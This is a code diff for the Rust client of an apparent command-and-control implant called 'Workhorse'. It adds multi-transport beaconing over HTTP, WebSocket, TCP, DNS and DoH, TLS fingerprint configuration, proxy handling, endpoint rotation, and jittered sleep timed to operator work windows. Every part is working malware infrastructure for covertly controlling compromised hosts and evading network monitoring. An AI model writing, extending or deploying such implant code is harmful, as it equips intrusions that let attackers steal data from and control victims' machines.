@@ -6,7 +6,8 @@ use prost::Message;
 use rand::Rng;
 
 use crate::capability;
-use crate::config::{ImplantConfig, Keys};
+use crate::carrier::CarrierState;
+use crate::config::{EndpointState, ImplantConfig, Keys};
 use crate::noise::{CipherState, Initiator};
 use crate::pb;
 use crate::serverkey;
@@ -42,7 +43,8 @@ pub struct Client {
     cfg: ImplantConfig,
     keys: Keys,
     http: reqwest::Client,
-    endpoints: Vec<String>,
+    carrier: CarrierState,
+    endpoints: Vec<EndpointState>,
     endpoint_idx: usize,
     peer_static: [u8; 32],
     previous_peer_static: Option<[u8; 32]>,
@@ -60,6 +62,7 @@ pub struct Client {
     pub jitter_pct: u32,
     pub long_tail_pct: u32,
     pub work_window: String,
+    work_window_obj: Option<crate::hbpolicy::Window>,
     handshake_at: Option<Instant>,
     bytes_since_rekey: u64,
     pub blob_kbps: u32,
@@ -67,22 +70,31 @@ pub struct Client {
 }
 
 impl Client {
-    pub fn new(cfg: ImplantConfig) -> Result<Self, String> {
+    pub fn new(mut cfg: ImplantConfig) -> Result<Self, String> {
         let keys = cfg.keys()?;
-        let mut builder = reqwest::Client::builder()
-            .danger_accept_invalid_certs(true)
-            .timeout(Duration::from_secs(20));
-        if let Some(proxy) = cfg.proxy_url.as_ref().filter(|p| !p.trim().is_empty()) {
-            let p = reqwest::Proxy::all(proxy.trim()).map_err(|e| format!("config: proxy: {e}"))?;
+        if cfg.edge.is_some() || cfg.beacon_shaping.is_some() {
+            return Err("config: edge/beacon shaping is not supported by the Rust Workhorse yet; use --implant-lang go or remove edge/beacon config".into());
+        }
+        let proxy = match cfg.proxy_url.as_ref().map(|s| s.trim()).filter(|s| !s.is_empty()) {
+            Some(raw) => Some(crate::proxy::ProxyConfig::parse(raw)?),
+            None => None,
+        };
+        let tls_fp = crate::tls::TlsFingerprintConfig::parse_option(&cfg.tls_fingerprint)?;
+        let mut builder = reqwest::Client::builder().timeout(Duration::from_secs(20));
+        if let Some(raw) = cfg.proxy_url.as_ref().filter(|p| !p.trim().is_empty()) {
+            let p = reqwest::Proxy::all(raw.trim()).map_err(|e| format!("config: proxy: {e}"))?;
             builder = builder.proxy(p);
         }
+        builder = crate::tls::apply_to_reqwest(builder, tls_fp.as_ref())?;
         let http = builder.build().map_err(|e| format!("http client: {e}"))?;
-        let endpoints = cfg.http_endpoints();
+        let endpoints = cfg.endpoint_states();
         if endpoints.is_empty() {
-            return Err("config: no http/https endpoint available for Rust Phase 1 carrier".into());
+            return Err("config: no endpoint available for Rust Workhorse carrier".into());
         }
+        cfg.proxy_url = None;
+        let carrier = CarrierState::new(proxy, tls_fp);
         let mut client = Self {
-            keys, http, endpoints, endpoint_idx: 0,
+            keys, http, carrier, endpoints, endpoint_idx: 0,
             peer_static: keys_config_peer(&cfg)?,
             previous_peer_static: None,
             server_key_epoch: cfg.peer_static_epoch(),
@@ -91,7 +103,7 @@ impl Client {
             session_id: String::new(), transport_id: String::new(),
             send_seq: 0, last_recv_seq: 0, epoch: 0, rekey_to: 0,
             sleep_sec: cfg.sleep_sec, jitter_pct: cfg.jitter_pct,
-            long_tail_pct: 0, work_window: String::new(),
+            long_tail_pct: 0, work_window: String::new(), work_window_obj: None,
             handshake_at: None, bytes_since_rekey: 0,
             blob_kbps: 0, tasks_per_min: 0,
             cfg,
@@ -100,7 +112,7 @@ impl Client {
         Ok(client)
     }
 
-    fn current_endpoint(&self) -> String {
+    fn current_endpoint(&self) -> EndpointState {
         self.endpoints[self.endpoint_idx % self.endpoints.len()].clone()
     }
 
@@ -112,7 +124,7 @@ impl Client {
 
     pub fn set_endpoints(&mut self, candidates: &[pb::EndpointCandidate]) {
         let now = capability::now_unix();
-        let mut next: Vec<(u32, String)> = Vec::new();
+        let mut next: Vec<EndpointState> = Vec::new();
         for ep in candidates {
             let uri = ep.uri.trim().trim_end_matches('/').to_string();
             if uri.is_empty() {
@@ -124,25 +136,22 @@ impl Client {
             if let Some(ex) = ep.expires_at.as_ref() {
                 if ex.seconds > 0 && now > ex.seconds { continue; }
             }
-            let tr = ep.transport.to_lowercase();
-            let lower = uri.to_lowercase();
-            if !(lower.starts_with("http://") || lower.starts_with("https://")) {
+            let tr = ImplantConfig::derive_transport(&uri, &ep.transport);
+            if !matches!(tr.as_str(), "http" | "ws" | "wss" | "tcp" | "doh" | "dohs" | "dns") {
                 continue;
             }
-            if !(tr.is_empty() || tr == "http") {
-                continue;
-            }
-            next.push((ep.priority, uri));
+            next.push(EndpointState { url: uri, transport: tr, priority: ep.priority });
         }
         if next.is_empty() {
             return;
         }
-        next.sort_by_key(|(p, _)| *p);
-        self.endpoints = next.into_iter().map(|(_, u)| u).collect();
+        next.sort_by_key(|e| e.priority);
+        self.endpoints = next;
         self.endpoint_idx = 0;
     }
 
     pub fn reset_transport(&mut self) {
+        self.carrier.reset();
         self.send = None;
         self.recv = None;
         self.session_id.clear();
@@ -155,23 +164,12 @@ impl Client {
     }
 
     pub async fn post(&mut self, path: &str, body: Vec<u8>, transport_id: Option<&str>) -> Result<(Vec<u8>, u16), ClientError> {
-        let base = self.current_endpoint();
-        let url = format!("{base}{path}");
-        let mut req = self.http.post(&url)
-            .header("Content-Type", "application/x-protobuf")
-            .body(body);
-        if let Some(tid) = transport_id {
-            req = req.header("X-CS-Transport", tid);
-        }
-        match req.send().await {
-            Ok(resp) => {
-                let status = resp.status().as_u16();
-                let data = resp.bytes().await.map_err(|e| ClientError::Other(format!("read response: {e}")))?.to_vec();
-                Ok((data, status))
-            }
+        let ep = self.current_endpoint();
+        match self.carrier.post(&self.http, &ep, path, body, transport_id).await {
+            Ok(out) => Ok(out),
             Err(e) => {
                 self.rotate_endpoint();
-                Err(ClientError::Other(format!("http post {path}: {e}")))
+                Err(ClientError::Other(e))
             }
         }
     }
@@ -239,7 +237,7 @@ impl Client {
         Ok(())
     }
 
-    pub fn build_poll_bundle(&self, results: &[pb::TaskResult], controls: &[pb::ControlMessage]) -> Result<pb::FrameBundle, ClientError> {
+    pub fn build_poll_bundle(&self, results: &[pb::TaskResult], controls: &[pb::ControlMessage], extra_frames: &[pb::Frame]) -> Result<pb::FrameBundle, ClientError> {
         let mut frames = Vec::new();
         let hb = pb::Heartbeat {
             session_id: self.session_id.clone(),
@@ -260,6 +258,9 @@ impl Client {
             let payload = res.encode_to_vec();
             frames.push(wire::make_frame(pb::FrameType::Task, pb::FramePriority::TaskResult, seq, &res.task_id, payload));
             seq += 1;
+        }
+        for extra in extra_frames {
+            frames.push(extra.clone());
         }
         let bundle = pb::FrameBundle { version: wire::BUNDLE_VERSION, frames };
         wire::validate_frame_bundle(&bundle)?;
@@ -314,15 +315,27 @@ impl Client {
             self.jitter_pct = self.cfg.jitter_pct;
             self.long_tail_pct = 0;
             self.work_window.clear();
+            self.work_window_obj = None;
             return Ok(());
         }
-        if p.sleep_sec > 86400 { return Err("heartbeat policy: sleep_sec out of range".into()); }
-        if p.jitter_pct > 90 { return Err("heartbeat policy: jitter_pct out of range".into()); }
-        if p.long_tail_pct > 400 { return Err("heartbeat policy: long_tail_pct out of range".into()); }
+        if p.sleep_sec > crate::hbpolicy::MAX_SLEEP_SEC {
+            return Err("heartbeat policy: sleep_sec out of range".into());
+        }
+        if p.jitter_pct > crate::hbpolicy::MAX_JITTER_PCT {
+            return Err("heartbeat policy: jitter_pct out of range".into());
+        }
+        if p.long_tail_pct > crate::hbpolicy::MAX_LONG_TAIL_PCT {
+            return Err("heartbeat policy: long_tail_pct out of range".into());
+        }
+        let window = crate::hbpolicy::parse_window(&p.work_window)?;
         self.sleep_sec = p.sleep_sec;
         self.jitter_pct = p.jitter_pct;
         self.long_tail_pct = p.long_tail_pct;
-        self.work_window = p.work_window.split_whitespace().collect::<Vec<_>>().join(" ");
+        self.work_window = window
+            .as_ref()
+            .map(|w| w.as_str().to_string())
+            .unwrap_or_default();
+        self.work_window_obj = window;
         Ok(())
     }
 
@@ -415,7 +428,8 @@ impl Client {
             let extra = base.as_secs_f64() * pct * u * u * u;
             base = Duration::from_secs_f64(base.as_secs_f64() + extra);
         }
-        base
+        let now: chrono::DateTime<chrono::Utc> = std::time::SystemTime::now().into();
+        crate::hbpolicy::next_idle_sleep(now, base, self.work_window_obj.as_ref())
     }
 }
 
